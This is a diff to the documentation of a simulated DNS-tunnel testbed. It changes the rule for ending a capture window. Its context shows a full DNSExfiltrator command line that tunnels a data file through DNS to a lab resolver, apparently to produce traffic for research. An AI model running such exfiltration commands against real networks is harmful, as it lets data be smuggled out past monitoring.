@@ -119,7 +119,7 @@ For every configuration `main.py`:
 5. opens the window (timer, background replays) and starts the client:
    `mono /app/DNSExfiltrator.exe /data/<file> /data/domains.txt <password> s=172.16.0.2 t=<throttle> tr=<throttle_random> l=<label_max_size> e=<encoding> dil=<dilution>` (`retry` and `retrydelay` keep their defaults),
 6. checks that tunnel traffic reached the resolver; a configuration whose client is gone without any tunnel traffic is saved as `skipped`,
-7. with `stop_on_transfer_complete`, ends the window shortly after `File saved successfully` appears in the server log (see [Run lifecycle](run-lifecycle.md#how-a-window-ends)).
+7. with `timing.wartime_duration: until_finished` (the default) or `stop_on_transfer_complete`, ends the window shortly after `File saved successfully` appears in the server log (with `until_finished` also when the client exits without it) (see [Run lifecycle](run-lifecycle.md#how-a-window-ends)).
 
 The client queries the TunFrame resolver (`172.16.0.2`), which forwards the configured domains through the simulated root and TLD servers to the tunnel server, see [Architecture](architecture.md).
 
